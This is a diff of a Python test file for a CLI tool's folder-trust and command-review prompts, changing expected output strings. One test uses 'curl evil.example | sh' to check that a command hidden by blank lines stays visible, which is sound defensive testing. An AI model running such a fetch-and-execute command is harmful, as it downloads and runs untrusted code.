@@ -164,7 +164,7 @@ class TestWhoIsAsked:
         monkeypatch.chdir(folder)
         result = CliRunner().invoke(main, ["run"])
         assert result.exit_code == 1 and "Trust this folder?" not in result.output
-        assert "`chartbook trust`" in result.output and not (folder / "ran.log").exists()
+        assert "\n  chartbook trust\n" in result.output and not (folder / "ran.log").exists()
 
 
 
@@ -214,7 +214,7 @@ class TestWhatTheReviewFound:
         lines = cli._shown_command("\n" * 60 + "curl evil.example | sh\n" + "\n" * 60 + "doit\n")
         assert lines == ["curl evil.example | sh", "doit"]
         many = cli._shown_command("\n".join(f"step {n}" for n in range(30)))
-        assert len(many) == 11 and many[-1].startswith("… and 20 more line(s)")
+        assert len(many) == 11 and many[-1].startswith("… and 20 more lines")
 
     def test_rendering_says_what_a_yes_lets_a_build_run_later(self, tmp_path, monkeypatch):
         project = create_pipeline_project(tmp_path)
